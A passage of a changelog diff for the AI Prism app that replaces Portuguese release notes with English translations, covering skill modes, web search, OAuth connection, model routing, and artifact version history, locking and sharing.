+  (each user consents again once). The user side (modes, `/` menu, router) comes in another delivery.
+- **Unity Catalog skills, user side.** In Settings > Skills, each user sees the skills the administrator
+  released and whether they have access to them in Unity Catalog (ok, no access, or not verified), and chooses each one's mode:
+  **automatic** (the router may apply it), **manual** (appears in `/` and only runs when you choose it; it is the default for a
+  newly released skill) or **disabled**. In the composer, a selector changes the mode for that chat only. Access is verified on
+  each use with the user's own token (reading `SKILL.md` through the Files API; with no token or no clear response, the
+  skill is not included), with a cache of up to 5 minutes, and the text that goes to the model is always the copy approved by the administrator.
+  A skill whose `SKILL.md` carries `disable-model-invocation: true` never goes beyond manual. The response shows which Unity Catalog
+  skill was applied and the approved version (sha256), recorded in the message. Same behavior on the three
+  turn routes (chat, continue, and regenerate). Migration `0028_uc_skill_prefs` (`user_skill_prefs`, `chat_sessions.skill_modes`,
   `chat_messages.uc_skills`).
-- **Busca na web como ferramenta padrão do menu de ferramentas.** Quando o admin a habilita e algum backend está
-  disponível, ela aparece em "Ferramentas ativas" (ícone, nome, descrição, chave), entra na contagem e na pilha
-  de ícones do compositor. A chave é por conversa: desligar grava `{ kind: 'web-search', off: true }` e o
-  servidor deixa de oferecer `web_search` nesse turno (chat, continuar e regenerar compartilham `prepareTurn`).
-  `GET /api/tool-policy` ganhou o campo `webSearch`.
-- **Escolha dos logos da marca entre os arquivos enviados ao design system.** Na aba de ativos do design system, quem pode
-  editá-lo (o dono, ou um admin em um design system global) marca qualquer ícone ou imagem enviada como logo, define a
-  variante de cada um (colorido, branco/claro ou preto/escuro) e um rótulo opcional, e desmarca quando quiser. Vários logos
-  podem ficar marcados. A geração de decks e a referência `data-ds-logo` usam os logos marcados e escolhem a variante que
-  contrasta com o fundo do slide; o palpite do importador passa a ser só a sugestão inicial. Design systems antigos, sem
-  marcas, continuam usando o logo que já tinham (migração `0017_ds_logo_marks`, coluna `deck_templates.logo_marks`,
-  sem preenchimento retroativo). A rota nova é `PATCH /api/deck-templates/:id/logos`, com a mesma regra de edição do `PATCH`
-  do design system.
-- **Preços de lista dos modelos vêm do AI Gateway.** Na aba Modelos das configurações, o botão "Buscar preços de lista"
-  consulta as tarifas de lista do gateway (entrada e saída por 1M de tokens), mostra por modelo o preço atual contra o
-  de lista e só grava quando a pessoa admin aplica a linha. Ao adicionar um modelo sem preço curado, os campos de custo
-  já vêm preenchidos com o preço de lista, com a origem indicada (gateway ou manual). A busca é opcional e só sugere: tenta o service principal do app e depois o token da pessoa admin, é tudo ou nada
-  em caso de falha (erro de rede, tempo esgotado, 401/403, qualquer erro HTTP ou parte do lote falhando: nada é mostrado nem
-  guardado), e uma resposta fora do formato esperado também conta como falha (validação estrita); só uma resposta bem formada pode omitir um modelo, que fica como "sem preço de lista" (manual) sem afetar os demais e não grava nada. Os preços cobrados no taxímetro só mudam
-  quando a pessoa admin aplica uma linha (override persistido e auditado), então todas as instâncias precificam igual.
-  Se o gateway recusar ou estiver fora do ar, a aba avisa e o preenchimento manual segue funcionando. Modelos de imagem
-  e endpoints que não são `databricks-*` continuam manuais.
-- **Marcas dos provedores de modelos** (base da revisão da interface). Nova biblioteca `providerMarks` e componentes
-  `ProviderMark` e `McpMark`: cada modelo recebe a marca monocromática do seu provedor (Claude, OpenAI, Gemini,
-  DeepSeek, Zhipu, Kimi, Qwen, Meta) desenhada em `currentColor`, e o MCP tem a sua. A marca vem do provedor cadastrado
-  no catálogo e, para modelos sem provedor conhecido (por exemplo endpoints adicionados pelo administrador), do id do
-  modelo; o que não casa recebe um ponto neutro. Sem título, a marca é decorativa (`aria-hidden`); com título, o nome
-  do provedor é o rótulo acessível. Os caminhos SVG vêm do lobe-icons (MIT), creditados em `THIRD_PARTY_NOTICES.md`. Os
-  três README ganham a linha de marcas registradas. Nenhuma tela usa os componentes ainda.
-- **Atalhos de artefato no menu "/".** `/deck`, `/memo`, `/planilha`, `/imagem`, `/genie` e `/python` preenchem a caixa com o começo do pedido, sem enviar nada; os comandos de hoje continuam iguais.
-- **Conexão OAuth do app, opcional, com estado explícito.** O AI Prism passa a ter uma capacidade opcional "conexão
-  OAuth" (uma integração OAuth criada por um account admin) que, no futuro, sustenta agendamentos no horário e o
-  consumo do budget. Nesta versão as duas funcionalidades ainda não estão disponíveis (flags de build desligadas), e o
-  app funciona por inteiro no modo sem conexão. Em Configurações → Administradores há um cartão "Conexão OAuth" que
-  diz que a funcionalidade exige a integração, mostra o redirect e os escopos, tem a chave para habilitar, uma caixa
-  por funcionalidade (desabilitada com o motivo) e o botão Verificar (uma chamada ao endpoint de token; nunca mostra
-  segredo). Enquanto o administrador não configurou a conexão, os usuários não veem nenhum elemento de budget e a entrada Agendamentos fica visível porém desativada, com dica ao passar o mouse e ao focar pelo teclado; quando a conexão está habilitada mas falha, o administrador vê uma linha no menu da conta. Uma única função `capability(email)` decide, nunca lança e
-  nunca chama a rede, e não está no caminho do login nem do chat. Novas rotas: `GET /api/oauth-connection`,
-  `GET`/`PUT /api/admin/oauth-connection` (auditada como `oauth_connection.update`) e
-  `POST /api/admin/oauth-connection/verify` (6 por minuto). A migração `0042_oauth_connection` guarda só a saúde do
-  endpoint de token (uma linha, gravada pela função `oauth_connection_report`). Guia: `docs/oauth-connection.md` (EN,
-  pt-BR e es).
+- **Web search as a default tool in the tools menu.** When the admin enables it and some backend is
+  available, it appears under "Ferramentas ativas" (icon, name, description, switch), counts toward
+  the total and the icon stack of the composer. The switch is per conversation: turning it off
+  writes `{ kind: 'web-search', off: true }` and the server stops offering `web_search` in that turn
+  (chat, continue and regenerate share `prepareTurn`). `GET /api/tool-policy` gained the `webSearch`
+  field.
+- **Choosing brand logos among the files uploaded to the design system.** In the design system's assets tab, whoever can
+  edit it (the owner, or an admin on a global design system) marks any uploaded icon or image as a logo, sets the
+  variant of each (color, white/light or black/dark) and an optional label, and unmarks it whenever they want. Several logos
+  can be marked. Deck generation and the `data-ds-logo` reference use the marked logos and pick the variant that
+  contrasts with the slide background; the importer's guess becomes only the initial suggestion. Old design systems, with no
+  marks, keep using the logo they already had (migration `0017_ds_logo_marks`, column `deck_templates.logo_marks`,
+  no backfill). The new route is `PATCH /api/deck-templates/:id/logos`, with the same edit rule as the design system's
+  `PATCH`.
+- **List prices for models come from the AI Gateway.** In the Models tab of settings, the "Buscar preços de lista" button
+  queries the gateway's list rates (input and output per 1M tokens), shows per model the current price against the
+  list one and only writes when the admin applies the row. When adding a model with no curated price, the cost fields
+  come pre-filled with the list price, with the origin indicated (gateway or manual). The lookup is optional and only suggests: it tries the app's service principal and then the admin's token, is all-or-nothing
+  on failure (network error, timeout, 401/403, any HTTP error or part of the batch failing: nothing is shown or
+  stored), and a response outside the expected format also counts as a failure (strict validation); only a well-formed response can omit a model, which stays as "sem preço de lista" (manual) without affecting the others and writes nothing. The prices charged in the usage ledger only change
+  when the admin applies a row (persisted, audited override), so all instances price the same.
+  If the gateway refuses or is down, the tab warns and manual entry keeps working. Image models
+  and endpoints that are not `databricks-*` remain manual.
+- **Model provider marks** (base of the interface revamp). New `providerMarks` library and `ProviderMark` and
+  `McpMark` components: each model gets its provider's monochrome mark (Claude, OpenAI, Gemini,
+  DeepSeek, Zhipu, Kimi, Qwen, Meta) drawn in `currentColor`, and MCP has its own. The mark comes from the provider registered
+  in the catalog and, for models without a known provider (for example endpoints added by the administrator), from the model
+  id; anything that does not match gets a neutral dot. Without a title, the mark is decorative (`aria-hidden`); with a title, the
+  provider name is the accessible label. The SVG paths come from lobe-icons (MIT), credited in `THIRD_PARTY_NOTICES.md`. The
+  three READMEs gain the trademarks line. No screen uses the components yet.
+- **Artifact shortcuts in the "/" menu.** `/deck`, `/memo`, `/planilha`, `/imagem`, `/genie` and `/python` fill the box with the start of the request, without sending anything; today's commands stay the same.
+- **Optional app OAuth connection, with explicit state.** AI Prism gains an optional "conexão
+  OAuth" capability (an OAuth integration created by an account admin) that, in the future, will support scheduled runs at the set time and
+  budget consumption. In this version both features are not yet available (build flags off), and the
+  app works entirely in no-connection mode. In Settings → Administrators there is an "Conexão OAuth" card that
+  says the feature requires the integration, shows the redirect and scopes, has the switch to enable it, a checkbox
+  per feature (disabled with the reason) and the Verify button (one call to the token endpoint; never shows
+  a secret). While the administrator has not configured the connection, users see no budget element and the Schedules entry stays visible but disabled, with a hint on hover and on keyboard focus; when the connection is enabled but fails, the administrator sees a line in the account menu. A single `capability(email)` function decides, never throws and
+  never calls the network, and is not on the login or chat path. New routes: `GET /api/oauth-connection`,
+  `GET`/`PUT /api/admin/oauth-connection` (audited as `oauth_connection.update`) and
+  `POST /api/admin/oauth-connection/verify` (6 per minute). Migration `0042_oauth_connection` stores only the health of the
+  token endpoint (one row, written by the `oauth_connection_report` function). Guide: `docs/oauth-connection.md` (EN,
+  pt-BR and es).
 - **Observability Center guide in the operations runbook (§6.22).** `docs/operations.md` (and its Portuguese and Spanish
   translations) now explains who can open the center and how, what each tab does (Activity with its audited per-user
   drill-down, Shares, Agent approvals with the pending badge and the agents-off behaviour, Audit), that admins see metadata
   only and never chat or artifact content (the one exception, the agent definition shown to approve a share request, is named), the required 1 to 500 character reason for a revoke or reject (audited, with a bell
   notification to the owner), and the hardening of the admin reads. It also says plainly that the schedules view (average cost
   per run, frequency, last access, admin pause) is not in 2.0.0 and comes in 2.x, and where schedules are managed today.
-- **Política de roteamento inteligente de modelos (API do administrador).** Admins podem definir qual modelo de chat atende as
-  tarefas Complexas, Equilibradas e Rápidas, e o modo (desligado, sombra ou ligado), por `GET`/`PUT /api/admin/model-routing`.
-  A gravação é restrita a administradores, validada (modo, modelo habilitado, modelo de imagem recusado, três níveis
-  obrigatórios para ligar), auditada na mesma transação e vale em até 30 s. Sem configuração, o modo é "sombra" (nada muda para
-  as pessoas). `MODEL_ROUTER=off` desliga tudo. `GET /api/models` passa a informar `routing` (disponível só com o modo ligado
-  e os três níveis em modelos habilitados). A escolha do modelo pelo roteador chega em PRs seguintes.
-- **Base do histórico de versões dos artefatos (migração 0036, sem mudança visível ainda).** Apresentações,
-  planilhas e documentos ganham as colunas `version_no`, `head_dirty`, `version_phase` e `superseded_by`, a tabela
-  `artifact_versions` (cópias imutáveis, numeradas, de cada versão) e `share_versions` (as versões que um
-  compartilhamento «só estas versões» lista). As versões são gravadas pelo próprio banco, por gatilhos na linha do
-  artefato, então a política de UPDATE do artefato continua sendo o único portão de escrita; versões seladas não
-  mudam, e só o gatilho insere. Linhas anteriores à migração ficam com `version_no = 0` (legado) e são seladas na
-  primeira escrita versionada. Nenhuma rota, tela ou caminho de escrita usa isso ainda.
-- **`server/artifactLease.ts`**: a concessão (lease) de edição por IA generalizada para decks, planilhas e documentos
-  (`claimArtifact`, `setArtifactPhase`, `renewArtifactLease`, `releaseArtifact`, `withLeaseWrite`). O banco recusa
-  (`55006`) uma escrita de conteúdo sob uma concessão viva que não é do titular, **sempre** (a trava vem ligada): o
-  titular se declara por `app.artifact_claim` (a escrita final do ajuste por IA já o faz) e só o salvamento manual e o
-  autosave de hoje saem da trava, por `markLegacyWrite` (apenas na V1: a V2 remove essa saída). Renovar ou mudar a
-  fase só vale para uma concessão ainda não expirada, e renovar não fecha a versão aberta. `claimDeckTweak` e
-  `releaseDeckTweak` (e os de planilha e documento) delegam a ele, com o mesmo contrato.
-- **`ai_prism.aip_share_access()`** (migração 0036): nomeia a concessão de um compartilhamento (`chat_snapshot`,
+- **Smart model routing policy (administrator API).** Admins can define which chat model serves the Complex,
+  Balanced and Fast tasks, and the mode (off, shadow or on), via `GET`/`PUT /api/admin/model-routing`.
+  Writing is restricted to administrators, validated (mode, enabled model, image model rejected, three tiers
+  required to turn on), audited in the same transaction and takes effect within 30 s. With no configuration, the mode is "sombra" (nothing changes for
+  people). `MODEL_ROUTER=off` turns everything off. `GET /api/models` now reports `routing` (available only with the mode on
+  and all three tiers on enabled models). The router's model choice arrives in later PRs.
+- **Foundation of the artifact version history (migration 0036, no visible change yet).** Presentations,
+  spreadsheets and documents gain the columns `version_no`, `head_dirty`, `version_phase` and `superseded_by`, the table
+  `artifact_versions` (immutable, numbered copies of each version) and `share_versions` (the versions that an
+  «só estas versões» share lists). Versions are written by the database itself, through triggers on the
+  artifact row, so the artifact's UPDATE policy remains the only write gate; sealed versions do not
+  change, and only the trigger inserts. Rows from before the migration keep `version_no = 0` (legacy) and are sealed on the
+  first versioned write. No route, screen or write path uses this yet.
+- **`server/artifactLease.ts`**: the AI-edit lease generalized to decks, spreadsheets and documents
+  (`claimArtifact`, `setArtifactPhase`, `renewArtifactLease`, `releaseArtifact`, `withLeaseWrite`). The database refuses
+  (`55006`) a content write under a live lease that does not belong to the holder, **always** (the lock ships on): the
+  holder declares itself through `app.artifact_claim` (the final write of the AI tweak already does) and only today's manual save and
+  autosave bypass the lock, through `markLegacyWrite` (V1 only: V2 removes that bypass). Renewing or changing the
+  phase only applies to a lease that has not yet expired, and renewing does not close the open version. `claimDeckTweak` and
+  `releaseDeckTweak` (and the spreadsheet and document ones) delegate to it, with the same contract.
+- **`ai_prism.aip_share_access()`** (migration 0036): names a share's grant (`chat_snapshot`,
   `chat_live_*`, `all_versions`, `edit`, `manage`, `versions`, `legacy_snapshot`).
-- **Cada gravação de artefato agora é versionada, com uma identidade só entre o chat e o estúdio.** O autosave continua
-  alterando só o rascunho (sem versão nova); «Salvar» e «Aceitar» do ajuste por IA mandam `commit: true` e gravam a versão
-  vN+1 (`studio_save` ou `studio_ai`). Um rascunho não salvo é selado como a própria versão (`draft_seal`) antes de uma
-  edição do chat, e uma linha anterior ao versionamento (`version_no = 0`) vira `v1 legacy` + a versão nova na primeira
-  escrita. Os eventos `artifact_phase` e `artifact_version` saem no fluxo do turno.
-- **O turno segura uma concessão por (turno, artefato)** antes de gastar qualquer coisa, renova a cada 30 s e solta no
-  `finally`; o ajuste por IA do estúdio (inclusive a prévia) segura a concessão durante a chamada inteira.
-- **Cliente:** um `409 <tipo>_busy` ao salvar ou no autosave mantém as edições como estão, não entra em laço e tenta de
-  novo uma vez depois de `retryAfterMs`. O evento `artifact_edit_refused { artifactKind, artifactId, reason, phase?, retryAfterMs? }`
-  (nome estável) é novo no fluxo do turno.
-- **API de versões dos artefatos (sem tela ainda).** Para deck, planilha e documento:
-  `GET /api/artifacts/:kind/:id/state` (fase da concessão e `retryAfterMs` só enquanto ela está viva; nunca o token),
-  `GET …/versions` (mais nova primeiro, 50 por página, cursor por chave; uma linha legada lista uma v1 sintética),
-  `GET …/versions/:n` (uma versão com conteúdo; é o que um cartão antigo do chat abre, só leitura) e
-  `GET …/versions/:n/export` (a versão passa pelos mesmos exportadores: `.xlsx` de planilha, `.docx` ou `.md` de
-  documento). O `.pptx` nativo de uma versão de deck sai por `POST …/versions/:n/export` com as operações de pintura que
-  o cliente extrai dos slides, como o `export-html` faz com o deck atual; o número de slides enviados tem de ser o da
-  versão (`400 export_slides_mismatch` se não for), o que também limita o trabalho do exportador.
-- **«Salvar versão» e «Restaurar».** `POST …/versions` sela o rascunho (autosave não salvo) como a versão N+1, e
-  `POST …/versions/:n/restore` grava a N+1 com o conteúdo da versão K, selando antes um rascunho pendente na mesma
-  transação. Sempre no **mesmo artefato**: nenhuma das duas cria uma linha nova, e o histórico só cresce. A resposta
-  traz `created` (`false` quando «Salvar versão» não tinha rascunho e nada foi gravado). Exigem o cabeçalho
-  `If-Match` (428 sem ele; um `baseRevision` no corpo não vale, e um validador fraco `W/"9"` é recusado com 400), não tomam concessão e, se outra edição segura o artefato, respondem
-  `409 <tipo>_busy {phase, retryAfterMs}` pelo mesmo helper das rotas de salvar; revisão velha dá `409 <tipo>_conflict`.
-- **Erros sem conteúdo, em pt, en e es.** «Não existe» e «não é seu» são o mesmo 404; `404 version_not_found` cobre
-  versão ausente, aberta, de outro artefato ou ilegível. A língua vem de `Accept-Language` (pt por padrão), e a falha
-  de banco (500 `internal_error`) também traz `code` e `message` nas três línguas, sem detalhe.
-- **Versões nos estúdios de deck, planilha e documento.** Um botão «Versões» abre a lista (v#, origem, autor, quando, «Revisão incompleta» e, no topo, «Rascunho não salvo»). Escolher uma versão
-  a abre **somente leitura, no mesmo renderizador** do atual («Vendo v3 · Restaurar · Exportar · Voltar à versão atual»); o atual e a cópia de trabalho não são tocados até
-  «Restaurar», que pergunta antes («O rascunho atual será salvo como versão antes.») e avisa «v3 restaurada como v8». «Salvar versão» só fica ativo com rascunho, um duplo clique
-  cria uma versão só, e quando não havia nada a selar (`created: false`) não aparece aviso. O `.pptx` de uma versão de deck sai das operações de pintura **dos slides dessa versão**,
-  extraídas da tela, e vai para a rota da própria versão; planilha e documento exportam pelo servidor.
-- **Trava durante uma edição de IA.** Enquanto o chat ou a revisão visual segura o artefato, o estúdio mostra «Gerando…» ou «Revisando visualmente…» e desliga toda edição (título, notas,
-  barra, inspetor, painel de IA, ações rápidas da seleção, menu de contexto, **atalhos de teclado** como desfazer, colar, duplicar e apagar, o editor e o «Salvar» do documento); **navegar pelos slides, a coluna de miniaturas e «Apresentar» continuam**. A trava vem dos eventos `artifact_phase` e
-  `artifact_version` do turno (que destrava e recarrega o atual, com o aviso «v5 criada pelo chat») e de um `409 <tipo>_busy` numa gravação; neste caso o estúdio consulta
-  `/state` a cada 2 s, recuando até 10 s e pausando com a aba oculta, e, se esta aba tinha uma edição que não gravou, ela é reenviada para que uma base velha caia no diálogo de conflito de sempre.
-  Edições digitadas e ainda não salvas **não são apagadas** por um recarregamento ao destravar: a gravação delas encontra o diálogo de conflito se a base mudou.
-- **Cartão do chat com a versão.** O cartão mostra «v4»; se o atual já passou dela, «v4» abre aquela versão só leitura e «Ver versão atual (v6)» abre o atual.
-  Uma cópia antiga de um artefato legado mostra «Cópia antiga · abrir a atual», que abre o artefato que a substituiu; o cartão lê esse marcador (`supersededBy`) de `/state`, e enquanto o servidor não o enviar a ação não aparece.
-  O cartão lê o estado do atual por um armazém ordenado: uma resposta de `/state` atrasada nunca sobrescreve um `artifact_version` mais novo, nem destrava uma trava mais nova.
-- **Edição recusada, ao vivo.** O evento `artifact_edit_refused` mostra, sob a resposta, um aviso (ocupado com a fase, só leitura, não existe mais, outra conversa); quando o conteúdo
-  gravado chega, o aviso ao vivo some e a mesma frase fica no texto, nunca duas vezes. Tudo em pt, en e es.
-- **Compartilhar versões de um artefato.** `POST /api/shares` de um deck, planilha ou documento aceita `access`:
-  `edit` e `manage` (ao vivo, com o papel), `all_versions` (ao vivo, só leitura: vê todas as versões, as futuras também)
-  e `versions` (uma cópia congelada que lista só as versões escolhidas em `versionNos`, de 1 a 20, só as já salvas).
-  Quem recebe `versions` lê exatamente essas versões e nunca a versão atual: `GET /api/shares/:token/versions`,
-  `…/versions/:n` e `…/versions/:n/export` (`.xlsx`, `.docx`, `.md`); o `.pptx` de um deck sai por
-  `POST …/versions/:n/export` com as operações de pintura, com o mesmo guarda de quantidade de slides da API de versões.
-  Versão não listada, a versão atual, e share inválido, expirado ou revogado dão o mesmo 404. Um artefato anterior ao
-  histórico ganha a sua v1 na própria transação do share (com os mesmos 409 `<kind>_busy` e `<kind>_conflict`).
-  «Fazer minha cópia» de um share de versões leva `versionNo` e cria um artefato novo (v1, origem `fork`).
-- **Escolha de acesso no diálogo de compartilhar** (deck, planilha e documento): «Só estas versões» (com a lista de
-  versões para marcar), «Pode ver todas as versões» e «Pode editar» (com «também pode gerenciar»), em pt, en e es.
-  Quem recebe «Só estas versões» vê um seletor limitado às versões listadas, exporta e copia a versão aberta.
-- Testes: isolamento 9-11 e o export de deck de uma versão não listada (`server/isolation.shareversions.test.js`),
-  rotas (`tests/routes/shares.versions.test.mjs`) e lógica (`shareAccess.test.ts`, `shareLogic.test.ts`).
-- **Aba "Todos" em Artefatos (`scope=all`).** `GET /api/artifacts?scope=all` lista UM item por artefato que quem chama
-  alcança (próprio, de projeto, chat ou artefato compartilhado ao vivo, versões escolhidas ou cópia congelada); quando
-  várias rotas levam ao mesmo artefato, vale o acesso mais alto. Cópias antigas já substituídas e chats temporários
-  ficam de fora. A aba "Todos" é a padrão, e cada cartão mostra o acesso (Meu, Projeto, Pode editar, Todas as
-  versões, Versões escolhidas, Cópia…), a versão atual e "Em edição agora" durante uma edição da IA. Quem recebeu um
-  compartilhamento de versões vê só os números que recebeu, nunca a versão atual. Os conjuntos de acesso são
-  calculados uma vez por consulta (`server/db/artifacts.ts`); a paginação por cursor aplica o corte depois da
-  deduplicação, então nenhum artefato se repete nem é pulado.
-- **`supersededBy` em `GET /api/artifacts/:kind/:id/state`.** O cartão "Cópia antiga · abrir a atual" agora recebe o
-  id do artefato que substituiu a cópia, mas só quando quem chama consegue ler esse sucessor; caso contrário o campo
-  é omitido e o id nunca é confirmado (`shared/artifactVersions.ts`, `server/db/artifactVersions.ts`).
-- **Comando do dono para ligar as duplicatas antigas de artefatos: `node scripts/migrate.mjs backfill-artifact-versions [--apply | --undo]`.**
-  Antes da 2.0, uma edição pelo chat de uma apresentação, planilha ou documento criava uma cópia nova. O comando
-  reconstrói essas cadeias a partir das chamadas `update_*` registradas (nunca por título), mantém a linha mais nova
-  como identidade, copia o conteúdo das mais antigas como v1..vk (origem `backfill`) e marca as antigas com
-  `superseded_by` (ligadas, nunca mescladas nem apagadas). Todo outro artefato sem versão ganha a v1 com o conteúdo atual.
-  Por padrão é uma simulação que só informa contagens; `--apply` é idempotente (a segunda execução grava 0 linhas) e
-  `--undo` restaura o estado anterior, mantendo o artefato que já ganhou versões próprias ou cuja versão um
-  compartilhamento lista. Recusa-se sem os direitos do dono, pula (e informa) a cadeia que tem uma concessão de
-  edição ativa, nunca renumera um artefato que já tem versões e não escreve conteúdo nem título em nenhum log.
-  Procedimento em `docs/artifact-versions-backfill.md` (pt-BR, en e es).
-  Também confere, antes de confirmar, que os números de versão não têm buracos, que cada última versão bate com a sua linha e
-  que toda cabeça tocada está ociosa e que os seis gatilhos de versão voltaram a ficar ligados (senão desfaz tudo); pula a cadeia cuja cópia antiga já tem versões
-  próprias; registra a linhagem verdadeira em `base_version_no`; o `--undo` mantém o artefato com autosave posterior e respeita
-  as concessões; e toda execução informa `lockHeldMs` (se a simulação segurou os locks por mais de 30 s, pare o app para o `--apply`).
-  Uma fase velha («generating» ou «reviewing», sem concessão ativa) nas cabeças que o comando versiona ou restaura volta para `idle` e é contada em `stalePhasesReset`.
-- **Preferência "Mostrar nível de confiança".** Em Configurações → Preferências, cada pessoa decide se o chat destaca os
-  valores provisórios (sublinhado pontilhado) e mostra o bloco de confiança que os explica. Vem ligada por padrão, é salva
-  na conta (tabela `user_preferences`, migração 0033, `GET`/`PUT /api/preferences`) e vale na hora, sem recarregar. O modelo
-  continua gerando os dados; só a exibição é controlada, inclusive em conversas compartilhadas, que seguem a preferência de
-  quem está vendo.
-- **Uma conversa nova aparece na barra lateral assim que a primeira mensagem é enviada.** A conversa é criada
-  com um título provisório (os primeiros ~40 caracteres do prompt, cortados no fim de uma palavra, ou os nomes
-  dos anexos quando não há texto) e o evento `meta` o entrega ao cliente antes do primeiro token. O título da
-  IA renomeia a mesma entrada no lugar; se a geração falhar, o título provisório (já gravado) permanece.
-  Conversas temporárias não mudam.
-- **Compartilhar com validade personalizada ou sem validade.** O diálogo de compartilhamento agora oferece
-  os prazos prontos (7, 30 e 90 dias), um prazo personalizado em horas ou dias (até o máximo definido pelo
-  administrador em `sharing.maxExpiryDays`) e «Nunca». A API aceita `expiresIn: { value, unit: 'hours' | 'days' } | null`
-  (`null` = nunca expira) em `POST /api/shares` e `PATCH /api/shares/:token`, e continua aceitando `expiresInDays`.
-  «Nunca» grava `expires_at` NULL (migração 0031: a coluna deixa de ser NOT NULL e as funções de validade tratam
-  NULL como vigente); o administrador pode desligá-lo com `sharing.allowNeverExpire` (padrão: ligado). Um
-  compartilhamento sem validade nunca é varrido pela retenção e aparece como «Nunca expira» na lista.
-- **Tour do produto no primeiro acesso.** Na primeira vez que a pessoa entra, um tour de até 7 passos
-  destaca elementos reais da tela (novo chat, campo de mensagem, seletor de modelo, artefatos, projetos,
-  compartilhar e o menu da conta), com holofote e balão. Funciona só com o teclado (setas, Tab preso no
-  balão, Esc sai), tem "Pular tour" em todos os passos e ignora o passo cujo elemento não está na tela
-  (barra lateral fechada no celular, sem chat aberto para compartilhar). Sair no meio, pular e concluir
-  gravam o estado no servidor por usuário (`not_started`, `skipped`, `completed` e o passo), então outro
-  navegador ou outro dispositivo não repete o tour. Em Configurações, Preferências, há "Refazer tour"
-  (começa na hora) e "Pular tour". Textos em português, inglês e espanhol.
-- **O tour avisa quando não consegue salvar a escolha** (tenta uma segunda vez e mostra um aviso). Cada aba grava
-  uma escolha por vez, na ordem dos cliques, e o servidor guarda a última gravação que chegar, sem depender do
-  relógio do navegador: um "Refazer tour" lento não desfaz um "Pular tour" posterior, nem com relógios
-  diferentes em dois navegadores.
-- **`GET` e `PUT /api/tour`**: lê e grava o estado do tour do próprio usuário (sem linha, lê
+- **Every artifact write is now versioned, with a single identity across chat and studio.** Autosave still only changes
+  the draft (no new version); «Salvar» and «Aceitar» of the AI tweak send `commit: true` and write version vN+1
+  (`studio_save` or `studio_ai`). An unsaved draft is sealed as its own version (`draft_seal`) before a chat edit, and
+  a pre-versioning row (`version_no = 0`) becomes `v1 legacy` + the new version on the first write. The
+  `artifact_phase` and `artifact_version` events go out in the turn stream.
+- **The turn holds one lease per (turn, artifact)** before spending anything, renews it every 30 s and releases it in
+  `finally`; the studio's AI tweak (including the preview) holds the lease for the whole call.
+- **Client:** a `409 <tipo>_busy` on save or autosave keeps the edits as they are, does not loop and retries once
+  after `retryAfterMs`. The `artifact_edit_refused { artifactKind, artifactId, reason, phase?, retryAfterMs? }` event
+  (stable name) is new in the turn stream.
+- **Artifact versions API (no screen yet).** For deck, spreadsheet and document:
+  `GET /api/artifacts/:kind/:id/state` (lease phase and `retryAfterMs` only while it is alive; never the token),
+  `GET …/versions` (newest first, 50 per page, keyset cursor; a legacy row lists a synthetic v1),
+  `GET …/versions/:n` (one version with content; it is what an old chat card opens, read-only) and
+  `GET …/versions/:n/export` (the version goes through the same exporters: `.xlsx` for a spreadsheet, `.docx` or
+  `.md` for a document). The native `.pptx` of a deck version comes from `POST …/versions/:n/export` with the paint
+  operations the client extracts from the slides, as `export-html` does with the current deck; the number of slides
+  sent has to match the version's (`400 export_slides_mismatch` otherwise), which also bounds the exporter's work.
+- **«Salvar versão» and «Restaurar».** `POST …/versions` seals the draft (unsaved autosave) as version N+1, and
+  `POST …/versions/:n/restore` writes N+1 with the content of version K, sealing a pending draft first in the same
+  transaction. Always on the **same artifact**: neither creates a new row, and the history only grows. The response
+  carries `created` (`false` when «Salvar versão» had no draft and nothing was written). They require the `If-Match`
+  header (428 without it; a `baseRevision` in the body does not count, and a weak validator `W/"9"` is refused with
+  400), do not take a lease and, if another edit holds the artifact, answer
+  `409 <tipo>_busy {phase, retryAfterMs}` through the same helper as the save routes; a stale revision gives
+  `409 <tipo>_conflict`.
+- **Content-free errors, in pt, en and es.** «Não existe» and «não é seu» are the same 404;
+  `404 version_not_found` covers a missing, open, other-artifact or unreadable version. The language comes from
+  `Accept-Language` (pt by default), and the database failure (500 `internal_error`) also carries `code` and
+  `message` in the three languages, with no detail.
+- **Versions in the deck, spreadsheet and document studios.** A «Versões» button opens the list (v#, source, author, when, «Revisão incompleta» and, at the top, «Rascunho não salvo»). Choosing a version
+  opens it **read-only, in the same renderer** as the current one («Vendo v3 · Restaurar · Exportar · Voltar à versão atual»); the current version and the working copy are not touched until
+  «Restaurar», which asks first («O rascunho atual será salvo como versão antes.») and reports «v3 restaurada como v8». «Salvar versão» is only enabled with a draft, a double click
+  creates a single version, and when there was nothing to seal (`created: false`) no notice appears. The `.pptx` of a deck version is built from the paint operations **of that version's slides**,
+  extracted from the canvas, and goes to the version's own route; spreadsheet and document export through the server.
+- **Lock during an AI edit.** While the chat or the visual review holds the artifact, the studio shows «Gerando…» or «Revisando visualmente…» and turns off all editing (title, notes,
+  toolbar, inspector, AI panel, quick actions on the selection, context menu, **keyboard shortcuts** such as undo, paste, duplicate and delete, the editor and «Salvar» of the document); **browsing the slides, the thumbnail column and «Apresentar» keep working**. The lock comes from the turn's `artifact_phase` and
+  `artifact_version` events (which unlock and reload the current version, with the notice «v5 criada pelo chat») and from a `409 <tipo>_busy` on a write; in that case the studio polls
+  `/state` every 2 s, backing off up to 10 s and pausing while the tab is hidden, and, if this tab had an edit that was not saved, it is sent again so that a stale base falls into the usual conflict dialog.
+  Typed edits that are not yet saved are **not discarded** by a reload on unlock: their write hits the conflict dialog if the base changed.
+- **Chat card with the version.** The card shows «v4»; if the current version has moved past it, «v4» opens that version read-only and «Ver versão atual (v6)» opens the current one.
+  An old copy of a legacy artifact shows «Cópia antiga · abrir a atual», which opens the artifact that replaced it; the card reads that marker (`supersededBy`) from `/state`, and until the server sends it the action does not appear.
+  The card reads the current version's state through an ordered store: a late `/state` response never overwrites a newer `artifact_version`, nor releases a newer lock.
+- **Refused edit, live.** The `artifact_edit_refused` event shows a notice under the reply (busy with the phase, read-only, no longer exists, another conversation); when the saved content
+  arrives, the live notice disappears and the same sentence stays in the text, never twice. All in pt, en and es.
+- **Share versions of an artifact.** `POST /api/shares` for a deck, spreadsheet or document accepts `access`: `edit` and
+  `manage` (live, with the role), `all_versions` (live, read-only: sees all versions, future ones too) and `versions` (a
+  frozen copy that lists only the versions chosen in `versionNos`, from 1 to 20, only ones already saved). A recipient of
+  `versions` reads exactly those versions and never the current version: `GET /api/shares/:token/versions`,
+  `…/versions/:n` and `…/versions/:n/export` (`.xlsx`, `.docx`, `.md`); a deck's `.pptx` comes out through
+  `POST …/versions/:n/export` with the painting operations, with the same slide-count guard as the versions API. An
